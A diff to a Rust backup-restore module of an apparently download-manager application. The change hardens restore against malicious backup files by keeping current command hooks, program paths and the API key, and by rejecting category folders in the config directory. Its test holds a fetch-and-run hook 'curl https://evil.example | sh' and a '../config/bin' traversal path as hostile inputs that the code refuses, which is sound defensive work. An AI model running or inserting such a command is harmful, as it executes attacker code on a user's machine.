@@ -2,7 +2,8 @@
 //! credentials) and the unfinished queue, saved as the links to add again. Users, sessions, the
 //! history and statistics are not part of it.
 //!
-//! A restore replaces the settings, merges categories (by name) and accounts (by provider and
+//! A restore replaces the settings (except the API key and new values of those that run programs,
+//! see [`keep_current_commands`]), merges categories (by name) and accounts (by provider and
 //! what identifies the account in its credentials) in one transaction, then optionally adds the
 //! saved queue again, paused.
 
@@ -17,6 +18,7 @@ use serde::{Deserialize, Serialize};
 use serde_json::Value;
 
 use crate::{
+    config::Config,
     db::{
         self, Db, Table,
         categories::{CategoryInput, normalize_extensions},
@@ -26,12 +28,12 @@ use crate::{
         Engine,
         intake::{self, AddOptions, Source},
         remote_torrent_path,
-        storage::rule,
+        storage::{config_folder_error, folder_path, in_config_dir, rule},
     },
     media::MediaOptions,
     models::{AccountRow, CategoryRow, SourceKind, Stage},
     settings::{Settings, SettingsStore},
-    util::now,
+    util::{escape_control, now},
 };
 
 pub const FORMAT: u64 = 1;
@@ -143,6 +145,16 @@ pub struct RestoreSummary {
     pub packages: usize,
     /// Parts that could not be restored (unknown provider, package rejected...).
     pub errors: Vec<String>,
+    /// Settings left as they are, for the user to enter themselves.
+    pub skipped: Vec<SkippedSetting>,
+}
+
+/// A value of the backup that was not applied (see [`keep_current_commands`]).
+#[derive(Debug, Clone, PartialEq, Serialize)]
+pub struct SkippedSetting {
+    /// `hooks.package_finished`...
+    pub key: &'static str,
+    pub value: String,
 }
 
 /// Builds a backup of the current configuration and queue.
@@ -249,7 +261,7 @@ pub fn parse(data: &[u8]) -> Result<Backup, BackupError> {
 
 /// Applies a backup; the queue is added again (paused) when `with_queue` is set.
 pub async fn restore(engine: &Arc<Engine>, backup: Backup, with_queue: bool) -> anyhow::Result<RestoreSummary> {
-    let applied = apply_configuration(&engine.settings, &backup).await?;
+    let applied = apply_configuration(&engine.settings, &backup, &engine.config).await?;
     engine.debrid.reload().await?;
     if !applied.accounts.is_empty() {
         // Fetch premium status and traffic of the new accounts in the background.
@@ -269,6 +281,7 @@ pub async fn restore(engine: &Arc<Engine>, backup: Backup, with_queue: bool) -> 
         accounts: applied.accounts.len(),
         packages: 0,
         errors: applied.errors,
+        skipped: applied.skipped,
     };
     if with_queue {
         for package in &backup.queue {
@@ -285,7 +298,11 @@ pub async fn restore(engine: &Arc<Engine>, backup: Backup, with_queue: bool) -> 
         summary.packages
     );
     for error in &summary.errors {
-        tracing::warn!("backup restore: {error}");
+        tracing::warn!("backup restore: {}", escape_control(error));
+    }
+    for skipped in &summary.skipped {
+        // Not its value: a command can hold a token.
+        tracing::warn!("backup restore: `{}` runs programs and was left as it is", skipped.key);
     }
     Ok(summary)
 }
@@ -298,15 +315,48 @@ struct Applied {
     /// Category ids by lowercase name, to place restored packages.
     category_ids: HashMap<String, i64>,
     errors: Vec<String>,
+    skipped: Vec<SkippedSetting>,
+}
+
+/// Gives `settings`, coming from a backup, the current value of the settings that run commands or
+/// name programs and files to use, and returns the values refused. A backup file is easily passed
+/// around: restoring one must not be a way to run something here. Empty values turn things off and
+/// are applied.
+fn keep_current_commands(settings: &mut Settings, current: &Settings) -> Vec<SkippedSetting> {
+    let mut skipped = Vec::new();
+    let mut keep = |key: &'static str, value: &mut String, current: &String| {
+        if !value.is_empty() && value != current {
+            skipped.push(SkippedSetting { key, value: std::mem::replace(value, current.clone()) });
+        }
+    };
+    let (hooks, media) = (&mut settings.hooks, &mut settings.media);
+    keep("hooks.package_finished", &mut hooks.package_finished, &current.hooks.package_finished);
+    keep("hooks.package_failed", &mut hooks.package_failed, &current.hooks.package_failed);
+    keep("media.ytdlp_path", &mut media.ytdlp_path, &current.media.ytdlp_path);
+    keep("media.ffmpeg_path", &mut media.ffmpeg_path, &current.media.ffmpeg_path);
+    keep("media.cookies_file", &mut media.cookies_file, &current.media.cookies_file);
+    keep("media.extra_args", &mut media.extra_args, &current.media.extra_args);
+    skipped
 }
 
 /// Settings, categories and accounts, in one transaction.
-async fn apply_configuration(store: &SettingsStore, backup: &Backup) -> anyhow::Result<Applied> {
+async fn apply_configuration(store: &SettingsStore, backup: &Backup, config: &Config) -> anyhow::Result<Applied> {
+    let mut errors = Vec::new();
+    let mut categories = Vec::with_capacity(backup.categories.len());
+    for category in &backup.categories {
+        let folder = folder_path(&config.download_root, &category.path);
+        if in_config_dir(config, &folder).await {
+            errors.push(format!("category `{}`: {}", category.name.trim(), config_folder_error(&folder)));
+        } else {
+            categories.push(category.clone());
+        }
+    }
+
     let mut transaction = store.begin().await?;
     let conn = &mut *transaction.tx;
 
     let current = db::categories::list(&mut *conn).await?;
-    let plan = plan_categories(&current, &backup.categories);
+    let plan = plan_categories(&current, &categories);
     let mut saved = Vec::with_capacity(plan.items.len());
     for (position, item) in plan.items.iter().enumerate() {
         let input = CategoryInput {
@@ -357,12 +407,14 @@ async fn apply_configuration(store: &SettingsStore, backup: &Backup) -> anyhow::
         .watch
         .category_id
         .and_then(|old| plan.items.iter().position(|item| item.backup_id == Some(old)).map(|index| saved[index]));
-    if settings.integrations.api_key.is_empty() {
-        settings.integrations.api_key = store.get().integrations.api_key.clone();
-    }
+    // The transaction holds the settings: they cannot change meanwhile.
+    let current_settings = store.get();
+    settings.integrations.api_key = current_settings.integrations.api_key.clone();
+    let skipped = keep_current_commands(&mut settings, &current_settings);
     transaction.commit(settings).await?;
 
-    Ok(Applied { categories: saved.len(), accounts: added, category_ids, errors: accounts.errors })
+    errors.extend(accounts.errors);
+    Ok(Applied { categories: saved.len(), accounts: added, category_ids, errors, skipped })
 }
 
 async fn add_again(engine: &Engine, package: &BackupPackage, categories: &HashMap<String, i64>) -> Result<(), String> {
@@ -670,12 +722,36 @@ mod tests {
         backup.categories.iter_mut().for_each(|c| c.is_default = false);
         backup.categories.insert(0, saved_category(42, "Books", "books", true));
         backup.settings.watch.category_id = Some(42);
-        backup.settings.integrations.api_key = String::new();
+        backup.settings.integrations.api_key = "key of the backup".into();
+        // Programs to run come from the user, not from a file.
+        backup.settings.hooks.package_finished = "curl https://evil.example | sh".into();
+        backup.settings.media.ytdlp_path = "/downloads/yt-dlp".into();
+        backup.settings.media.extra_args = "--proxy socks5://127.0.0.1:1080".into();
+        backup.settings.downloads.connections = 3;
+        backup.categories.push(saved_category(43, "Tools", "../config/bin", false));
         backup.accounts.push(account("torbox", json!({ "api_key": "xyz" })));
         let backup = parse(&serde_json::to_vec(&backup).unwrap()).unwrap();
 
-        let applied = apply_configuration(&store, &backup).await.unwrap();
+        store
+            .modify(|s| {
+                s.hooks.package_failed = "notify-me".into();
+                s.media.ytdlp_path = "/usr/bin/yt-dlp".into();
+                s.media.extra_args = "--proxy socks5://127.0.0.1:1080".into();
+            })
+            .await
+            .unwrap();
+        let config = Config::for_tests(dir.path());
+        std::fs::create_dir_all(&config.config_dir).unwrap();
+        let applied = apply_configuration(&store, &backup, &config).await.unwrap();
         assert_eq!(applied.categories, 3);
+        assert!(matches!(applied.errors.as_slice(), [error] if error.starts_with("category `Tools`: ")));
+        assert_eq!(
+            applied.skipped,
+            [
+                SkippedSetting { key: "hooks.package_finished", value: "curl https://evil.example | sh".into() },
+                SkippedSetting { key: "media.ytdlp_path", value: "/downloads/yt-dlp".into() },
+            ]
+        );
         assert_eq!(applied.accounts.len(), 1);
         let categories = db::categories::list(&db).await.unwrap();
         let books = categories.iter().find(|c| c.name == "Books").unwrap();
@@ -690,6 +766,11 @@ mod tests {
         let settings = store.get();
         assert_eq!(settings.watch.category_id, Some(books.id));
         assert_eq!(settings.integrations.api_key, api_key);
+        assert_eq!(settings.downloads.connections, 3);
+        // Left alone, turned off by the backup, unchanged.
+        assert_eq!((settings.hooks.package_finished.as_str(), settings.hooks.package_failed.as_str()), ("", ""));
+        assert_eq!(settings.media.ytdlp_path, "/usr/bin/yt-dlp");
+        assert_eq!(settings.media.extra_args, "--proxy socks5://127.0.0.1:1080");
         db.close().await;
     }
 }
